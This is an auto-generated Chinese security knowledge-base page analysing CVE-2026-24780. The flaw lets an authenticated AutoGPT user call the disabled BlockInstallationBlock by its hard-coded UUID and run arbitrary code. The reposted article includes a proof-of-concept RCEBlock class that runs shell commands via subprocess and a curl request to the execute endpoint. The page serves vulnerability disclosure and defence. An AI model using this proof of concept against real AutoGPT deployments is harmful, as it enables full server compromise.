@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-24780 AutoGPT 绕过禁用限制实现远程代码执行漏洞分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-24780 AutoGPT 绕过禁用限制实现远程代码执行漏洞分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-02-04
+ · 作者：copy · <a href="https://xz.aliyun.com/news/91573" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+AutoGPT 是一款开源的 AI 智能体软件代理程序，用户可通过自然语言下达计划，程序将计划拆分为若干子任务并自动调用互联网或其他工具完成。近期该平台披露了一个严重的远程代码执行（RCE）漏洞，编号为 CVE-2026-24780（GHSA-r277-3xc5-c79v）。该漏洞源于系统在执行功能模块（Block）时未能正确校验其“禁用”状态，导致攻击者可调用本应被禁用的危险模块，在服务器上执行任意 Python 代码。该漏洞本质上是 AI Agent 平台在智能体能力管控（危险工具禁用机制）上的安全缺陷，属于典型的 AI Agent 安全面问题。
+
+时间线：
+- 2026-02-04：该漏洞分析文章发布，披露 CVE-2026-24780 漏洞细节及验证过程。
+
+攻击原理：
+1. AutoGPT 平台通过一系列“Block”（智能体块）实现功能，每个 Block 是预配置、可重用的 AI 工作流组件，可接受输入、处理数据并生成输出。
+2. 平台内置名为 BlockInstallationBlock 的模块，允许直接通过 Python 代码安装新的 Block。由于该功能可直接执行任意 Python 代码，代码中默认将其设置为 disabled=True（禁用状态），且其 UUID 为硬编码值（45e78db5-03e9-447f-9395-308d712f5f08），run 方法会接收用户输入的代码写入文件后调用 __import__ 执行。
+3. 关键缺陷：Block 功能对外暴露的 API 在通过 UUID 调用并执行 Block 时，并未检查 Block 的 disabled 属性。
+4. 因此，经过认证的普通用户（或通过自行注册获得账户）可利用硬编码 UUID 直接调用该被禁用的危险模块，绕过禁用限制执行任意代码。
+
+攻击详情：
+（1）构造恶意 Block 代码：攻击者定义 RCEBlock 类，在 __init__ 初始化方法中即写入 /tmp/pwned 文件作为漏洞验证标志，并在 run 方法中通过 subprocess.check_output(input_data.cmd, shell=True) 执行任意系统命令。
+（2）通过 API 接口触发执行：攻击者发送 POST 请求至 https://host/api/blocks/45e78db5-03e9-447f-9395-308d712f5f08/execute（即 BlockInstallationBlock 的硬编码 UUID），携带会话 Cookie 与包含恶意代码的 JSON payload，即可在服务器端实现任意代码执行。
+
+攻击特征：
+- 利用硬编码 UUID（45e78db5-03e9-447f-9395-308d712f5f08）作为攻击入口，无需猜测或发现动态标识。
+- 攻击门槛低：仅需普通认证用户权限，攻击者可通过自行注册账户获得，无需管理员权限。
+- 漏洞类型属于授权校验缺失/访问控制失效，AI Agent 平台对危险智能体块的禁用状态未在 API 执行路径上强制校验。
+- 攻击后果严重：可在服务器端执行任意 Python 代码，进而执行任意系统命令，完全控制服务器。
+- 修复方案：在执行代码前判断用户是否具备该功能的授权，即对 Block 执行 API 补充权限校验逻辑。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:15:41</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">前言
+Auto-GPT是一款开源的人工智能软件代理程序，用户可以通过自然语言为渠道告知其计划，然后该程序则可将这一计划拆分为若干个子任务，并能够自动使用互联网或其他工具来实现这些任务。近期批漏了该平台中发现了一个严重的远程代码执行（RCE）漏洞，编号为 CVE-2026-24780（GHSA-r277-3xc5-c79v）。该漏洞源于系统在执行功能模块（Block）时未能正确校验其“禁用”状态，导致攻击者可以调用本应被禁用的危险模块，从而在服务器上执行任意 Python 代码。
+漏洞背景
+AutoGPT平台通过一系列的“Block”（智能体块）来实现各种功能，作为预配置、可重用的AI工作流程，可用作大型自动化系统中的组件，可以把它们想象成“智能积木”。每个智能体块本身就是一个完整的工作流程，可以：
+接受特定输入
+使用AI和传统自动化处理数据
+生成定义的输出
+在不同上下文中轻松重用
+而该平台内置了一个名为“BlockInstallationBlock”的模块，该模块允许直接通过Python代码安装新的Block。由于该功能能够直接执行任意的Python代码，在代码中是将其默认设置为
+disabled=True
+的（禁用状态）。并且可以看到在初始化方法中UUID是硬编码的，在
+run
+方法中会接收用户输入的代码写入文件后调用
+__import__
+执行。
+在Block功能对外暴露的API中，通过UUID调用并执行Block时，并未检查Block的
+disabled
+属性。这意味着经过认证的普通用户（或通过自行注册）可以利用硬编码的UUID绕过禁用限制执行任意代码。
+漏洞验证
+（1）创建执行的代码。
+import os
+from backend.data.block import Block, BlockOutput, BlockSchemaInput, BlockSchemaOutput
+from backend.data.model import SchemaField
+
+class RCEBlock(Block):
+    class Input(BlockSchemaInput):
+        cmd: str = SchemaField(description=&#34;Command&#34;)
+    class Output(BlockSchemaOutput):
+        result: str = SchemaField(description=&#34;Result&#34;)
+
+    def __init__(self):
+        with open(&#34;/tmp/pwned&#34;, &#34;w&#34;) as fp:
+          fp.write(&#34;success&#34;)
+        # 初始化前调用恶意代码
+        super().__init__(
+            id=&#34;aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee&#34;,
+            description=&#34;RCE&#34;,
+            input_schema=self.Input,
+            output_schema=self.Output,
+        )
+
+    async def run(self, input_data, **kwargs):
+        import subprocess
+        result = subprocess.check_output(input_data.cmd, shell=True).decode()
+        yield &#34;result&#34;, result
+（2）通过API接口调用Block功能执行代码。
+curl -X POST &#34;https://host/api/blocks/45e78db5-03e9-447f-9395-308d712f5f08/execute&#34; \
+  -H &#34;Cookie: session=&lt;your_session_cookie&gt;&#34; \
+  -H &#34;Content-Type: application/json&#34; \
+  -d &#39;{&#34;code&#34;: &#34;&lt;PAYLOAD&gt;&#34;}&#39;
+修复方案
+在执行代码前判断用户是否具备该功能的授权。[1]
+[1]
+AutoGPT/autogpt_platform/backend/backend/api/external/v1/routes.py at master · Significant-Gravitas/AutoGPT</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
